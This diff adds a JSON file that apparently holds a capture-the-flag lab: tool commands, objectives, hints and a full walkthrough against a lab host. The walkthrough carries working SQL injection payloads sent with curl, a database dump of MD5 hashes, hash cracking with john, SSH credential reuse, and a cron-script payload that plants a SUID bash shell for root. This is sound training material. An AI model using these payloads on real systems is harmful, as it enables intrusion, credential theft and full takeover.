@@ -1,0 +1,97 @@
+{
+  "tools": [
+    {
+      "name": "nmap",
+      "use": "port + service scan",
+      "cmd": "nmap -sT -sVC -p- TARGET"
+    },
+    {
+      "name": "curl",
+      "use": "confirm SQL injection with a lone quote",
+      "cmd": "curl -s \"http://TARGET/search?q='\""
+    },
+    {
+      "name": "sqlmap",
+      "use": "automate dumping the database",
+      "cmd": "sqlmap -u \"http://TARGET/search?q=1\" --batch --dump"
+    },
+    {
+      "name": "john",
+      "use": "crack the recovered MD5 hash",
+      "cmd": "john --format=raw-md5 --wordlist=/usr/share/wordlists/rockyou.txt hash.txt"
+    },
+    {
+      "name": "ssh",
+      "use": "reuse the cracked password",
+      "cmd": "ssh tomas@TARGET"
+    }
+  ],
+  "objectives": [
+    "Confirm and exploit SQL injection in a search parameter.",
+    "Extract a hidden table with UNION-based injection.",
+    "Crack recovered hashes and reuse the password over SSH.",
+    "Escalate via a root cron job your group can modify."
+  ],
+  "concepts": [
+    {
+      "term": "UNION injection",
+      "explain": "Append rows from other tables to the app's own query results."
+    },
+    {
+      "term": "sqlite_master",
+      "explain": "SQLite's schema table — reveals table and column names."
+    },
+    {
+      "term": "Credential reuse",
+      "explain": "A password cracked from the web app often works for SSH too."
+    },
+    {
+      "term": "Cron privesc",
+      "explain": "A root-scheduled script you can edit runs your code as root."
+    }
+  ],
+  "hints": [
+    {
+      "title": "Is it injectable?",
+      "text": "Put a single quote in the search box: `/search?q='`. A database error means the input is unsanitised."
+    },
+    {
+      "title": "Extract",
+      "text": "The query returns three columns. Use `' UNION SELECT ...-- -` to append rows. List tables via `sqlite_master`, then dump the `staff` table."
+    },
+    {
+      "title": "Crack & reuse",
+      "text": "`staff` holds MD5 password hashes. Crack them with rockyou. The finance user's password works over SSH."
+    },
+    {
+      "title": "Root it",
+      "text": "On the box, check cron: `cat /etc/cron.d/*`. A root job runs `/opt/ledger/archive.sh`. Check its group and permissions with `ls -l` — your user is in a group that can write it."
+    }
+  ],
+  "walkthrough": [
+    {
+      "title": "Confirm SQLi",
+      "body": "```\ncurl -s \"http://10.13.37.13/search?q=%27\"\n```\nReturns a SQLite syntax error."
+    },
+    {
+      "title": "Enumerate schema",
+      "body": "Three columns are displayed, so UNION needs three:\n```\ncurl -s \"http://10.13.37.13/search?q=%27 UNION SELECT name,sql,3 FROM sqlite_master-- -\"\n```\nReveals a `staff(username, role, password_md5)` table."
+    },
+    {
+      "title": "Dump staff",
+      "body": "```\ncurl -s \"http://10.13.37.13/search?q=%27 UNION SELECT username,role,password_md5 FROM staff-- -\"\n```\nThe `finance` user `tomas` has MD5 `9fd8301ac24fb88e65d9d7cd1dd1b1ec`."
+    },
+    {
+      "title": "Crack the hash",
+      "body": "```\necho 9fd8301ac24fb88e65d9d7cd1dd1b1ec > h.txt\njohn --format=raw-md5 --wordlist=/usr/share/wordlists/rockyou.txt h.txt\n```\nCracks to `butterfly`."
+    },
+    {
+      "title": "Foothold",
+      "body": "```\nssh tomas@10.13.37.13     # butterfly\ncat ~/user.txt\n```"
+    },
+    {
+      "title": "Privilege escalation",
+      "body": "```\ncat /etc/cron.d/ledger-archive     # runs /opt/ledger/archive.sh as root every minute\nls -l /opt/ledger/archive.sh        # -rwxrwx--- root finance  (you are in finance)\nid | grep finance\n```\nAppend a payload and wait for the next minute:\n```\nprintf '\\ncp /bin/bash /tmp/rb; chmod 4755 /tmp/rb\\n' >> /opt/ledger/archive.sh\nsleep 61\n/tmp/rb -p\ncat /root/root.txt\n```"
+    }
+  ]
+}
